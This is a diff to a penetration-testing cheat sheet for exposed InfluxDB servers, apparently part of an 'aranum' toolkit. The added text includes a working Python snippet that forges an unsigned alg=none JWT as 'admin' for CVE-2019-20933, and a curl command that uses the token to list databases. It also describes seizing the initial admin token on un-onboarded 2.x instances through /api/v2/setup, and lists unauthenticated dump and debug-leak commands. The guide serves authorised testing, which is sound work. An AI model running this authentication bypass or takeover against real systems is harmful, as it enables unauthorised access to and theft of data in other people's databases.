@@ -22,6 +22,17 @@ curl -s "http://H:8086/debug/vars"                    # Go runtime stats, build 
 curl -s "http://H:8086/api/v2/setup"                  # 2.x? (onboarding/token model)
 ```
 
+**Branch on the `/ping` version header:**
+- 1.x with `SHOW DATABASES` succeeding → unauth-exposed, continue with the dump below.
+- 1.x with `SHOW DATABASES` rejected (`{"error":"unable to parse authentication credentials"}`)
+  → auth is on; the JWT path (CVE-2019-20933) is still the next test, but obtain explicit
+  sign-off before running it against a production node.
+- 2.x → `/query` is not the right endpoint; probe `/api/v2/setup` and check whether
+  the response says `"allowed": true` (un-onboarded instance: an operator with network
+  reach can POST `/api/v2/setup` to seize the initial admin token).
+- Port 8088 is Influx's backup/RPC channel and is **not** HTTP — the aranum dispatcher
+  does **not** test it; drive it manually with `influxd backup` against a reachable 8088.
+
 ## Quick wins
 
 ### Dump databases and measurements (unauth 1.x)
@@ -35,22 +46,40 @@ includes hostnames, internal IPs, request logs, and occasionally credentials log
 
 ### JWT auth bypass — CVE-2019-20933 ✏️
 ```sh
-# InfluxDB 1.x with an empty/blank shared secret: forge a JWT for any user
-python3 -c "import jwt,time;print(jwt.encode({'username':'admin','exp':int(time.time())+3600},'',algorithm='HS256'))"
+# InfluxDB 1.x shipped with `shared-secret` unset. When the server reads an
+# empty secret it accepts `alg=none` tokens with no signature at all.
+python3 - <<'PY'
+import base64, json, time
+hdr  = base64.urlsafe_b64encode(json.dumps({"alg":"none","typ":"JWT"}).encode()).rstrip(b"=").decode()
+body = base64.urlsafe_b64encode(json.dumps({"username":"admin","exp":int(time.time())+3600}).encode()).rstrip(b"=").decode()
+print(f"{hdr}.{body}.")           # trailing dot = empty signature
+PY
 curl -s -H "Authorization: Bearer <JWT>" "http://H:8086/query?q=SHOW+DATABASES"
 ```
-*Why:* if JWT auth is enabled with a blank/guessable shared secret, you sign a token for any
-username and bypass authentication entirely — the standard InfluxDB 1.x pre-auth CVE.
+*Why:* CVE-2019-20933 is specifically the unsigned-JWT path when `shared-secret` is unset —
+NOT an HS256 token with an empty key (that is a different class of bug and does not match
+the 1.x behaviour). If the server rejects the `alg=none` token, re-check whether JWT is
+even enabled before trying weak-secret variants.
 
 ### Debug vars → build + config leak
 ```sh
 curl -s "http://H:8086/debug/vars" | python3 -m json.tool | grep -Ei "version|commit|build|cmdline"
 ```
-*Why:* `/debug/vars` is unauthenticated and leaks the exact build/version (for CVE mapping)
-plus the process command line — sometimes revealing config paths and flags.
+*Why:* `/debug/vars` is unauthenticated **when exposed** and leaks the exact build/version
+(for CVE mapping) plus the process command line. Many 1.x deploys do serve it; many
+2.x deploys do not. The dispatcher only saves the raw response; it does not verify that
+the endpoint was actually open, so read the saved body before claiming the leak as real.
 
 ## aranum helpers
-- `aranumtoolkit/network/enum-influxdb.sh` — dispatcher (`/ping` version header, unauth `SHOW DATABASES`, `/debug/vars`).
+- `aranumtoolkit/network/enum-influxdb.sh` — dispatcher. Read-only HTTP only.
+  Per-target evidence lands under `$OUT/<ip>/`:
+  - `ping_<port>.txt` — `/ping` response + `X-Influxdb-Version` header.
+  - `query_<port>.txt` — unauth `SHOW DATABASES`.
+  - `debug_<port>.txt` — raw `/debug/vars`.
+  Then `_hints.txt` names the follow-ups. The dispatcher does **not** probe 8088,
+  does **not** attempt writes, and does **not** touch `/api/v2/setup`; the advertised
+  `--write` capability is unused today. Drive 2.x onboarding and 8088 backup manually
+  when the triage branch asks for them.
 
 ## Gotchas
 - InfluxDB 2.x (also 8086) uses token/org auth by default — `SHOW DATABASES` won't work; check `/api/v2/setup` (a `true` "allowed" means it's un-onboarded and you can seize the initial admin token).
